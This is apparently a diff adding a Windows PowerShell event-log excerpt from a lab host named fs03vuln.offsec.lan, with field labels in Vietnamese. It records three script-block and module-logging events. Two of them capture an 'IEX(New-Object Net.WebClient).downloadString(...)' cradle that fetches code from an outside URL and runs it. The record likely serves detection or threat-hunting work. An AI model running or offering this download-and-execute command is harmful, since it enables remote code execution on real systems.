@@ -1,0 +1,20 @@
+So su kien: 3
+Kenh: Microsoft-Windows-PowerShell/Operational
+Nguon: Microsoft-Windows-PowerShell
+Event ID: 4103, 4104
+May: fs03vuln.offsec.lan
+Khoang thoi gian: 2022-01-24 20:11:11.361954+00:00 den 2022-01-24 20:11:11.361954+00:00
+
+[1] 2022-01-24 20:11:11.361954+00:00 EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=fs03vuln.offsec.lan
+    MessageNumber=1
+    MessageTotal=1
+    ScriptBlockText="IEX(New-Object Net.WebClient).downloadString('https://miro.medium.com/max/1400/1*FnPDYeZVrGTbuE7Lj7JhgQ.png')"
+    ScriptBlockId=965150b4-b107-4cce-9d30-1d3c55a8a085
+[2] 2022-01-24 20:11:11.361954+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=fs03vuln.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 4.0 Host ID = 5a3793a4-31d1-4d3d-a8d1-4cd874d06e70 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe Engine V...
+    Payload=CommandInvocation(Out-Default): "Out-Default" ParameterBinding(Out-Default): name="InputObject"; value="IEX(New-Object Net.WebClient).downloadString('https://miro.medium.com/max/1400/1*FnPDYeZVrGTbuE7...
+[3] 2022-01-24 20:11:11.361954+00:00 EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=fs03vuln.offsec.lan
+    MessageNumber=1
+    MessageTotal=1
+    ScriptBlockText=prompt
+    ScriptBlockId=63d67bc9-5a54-4394-8b23-363e369f3c91
